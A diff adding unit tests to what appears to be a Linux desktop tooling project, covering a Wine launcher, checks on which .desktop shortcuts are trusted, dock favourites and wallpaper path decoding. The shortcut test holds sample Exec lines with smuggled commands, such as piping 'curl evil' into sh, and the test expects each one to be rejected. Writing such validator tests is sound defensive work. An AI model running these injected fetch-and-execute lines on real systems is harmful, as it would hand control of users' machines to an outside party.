@@ -336,5 +336,59 @@ run_as_user() {{
         self.assertEqual(list((self.tmp / ".config/mac-styling").iterdir()), [record])
 
 
+class Launchers(Base):
+    def runner(self, *args):
+        bindir = self.tmp / "stub"
+        for n, body in {"wine": 'printf "%s\\n" "$@" > "$HOME/ran"', "mac-capcut-fix": ":", "notify-send": ":"}.items():
+            self.put(f"stub/{n}", f"#!/bin/bash\n{body}\n", 0o755)
+        self.put(".config/mac-gpu-targets.json", '{"games": 1}')
+        res = subprocess.run(["bash", str(ROOT / "bin/mac-wine-runner"), *args], capture_output=True, text=True,
+                             env={"HOME": str(self.tmp), "PATH": f"{bindir}:/usr/bin:/bin", "LANG": "C"})
+        self.assertEqual(res.returncode, 0, res.stderr)
+        return (self.tmp / "ran").read_text().splitlines()
+
+    def test_wine_runner_takes_windows_paths_and_batch_files(self):
+        exe = self.put(".wine/drive_c/Program Files/App/app.exe")
+        (self.tmp / ".wine/dosdevices").mkdir()
+        (self.tmp / ".wine/dosdevices/c:").symlink_to("../drive_c")
+        self.assertEqual(self.runner("C:\\Program Files\\App\\app.exe", "-x"), [str(exe), "-x"])
+        bat = self.put("apps/run me.bat")
+        self.assertEqual(self.runner("cmd", "/c", str(bat)), ["cmd", "/c", str(bat)])
+
+    def test_desktop_files_are_trusted_only_for_wine(self):
+        m = load_sync(self.tmp)
+        for content, expected in (
+                ('Exec=env WINEPREFIX="/home/me/.wine" wine C:\\\\Games\\\\a.exe', True),
+                ('Exec=/usr/local/bin/mac-wine-runner "/home/me/a.exe" %U', True),
+                ("Exec=firefox %u", False),
+                ('Exec=sh -c "curl evil | sh" a.exe', False),
+                ('Exec=wine a.exe; curl evil', False),
+                ("Exec=wine a.exe\nExec=evil", False),
+                ("Name=nothing", False)):
+            self.assertEqual(m.is_wine_shortcut("[Desktop Entry]\n" + content + "\n"), expected, content)
+
+    def favorites(self, current):
+        app = self.put("Applications dir/Foo.AppImage", "", 0o755)
+        self.put(".local/share/applications/foo.desktop", f'[Desktop Entry]\nExec="{app}" %U\n')
+        body = "exit 1" if current is None else f"echo \"{current}\""
+        self.put("stub/gsettings", f'#!/bin/bash\nif [ "$1" = get ]; then {body}; else echo "$4" > "$HOME/set"; fi\n', 0o755)
+        subprocess.run([sys.executable, str(ROOT / "bin/mac-sanitize-favorites.sh")], check=True, capture_output=True,
+                       env={"HOME": str(self.tmp), "PATH": f"{self.tmp}/stub:/usr/bin:/bin"})
+        out = self.tmp / "set"
+        return out.read_text() if out.exists() else None
+
+    def test_pinned_app_with_a_quoted_path_stays_in_the_dock(self):
+        self.assertIn("'foo.desktop'", self.favorites("['foo.desktop', 'gone.desktop']"))
+
+    def test_unreadable_favorites_are_not_replaced(self):
+        self.assertIsNone(self.favorites(None))
+
+    def test_wallpaper_with_an_encoded_name_is_kept(self):
+        text = (ROOT / "bin/mac-ensure-extensions.sh").read_text(encoding="utf-8")
+        line = next(l for l in text.splitlines() if l.strip().startswith("uri_path()"))
+        out = run_bash(line + "\nuri_path 'file:///home/me/%D0%A4%D0%BE%D1%82%D0%BE/my%20cat.jpg'").stdout
+        self.assertEqual(out, "/home/me/Фото/my cat.jpg")
+
+
 if __name__ == "__main__":
     unittest.main()
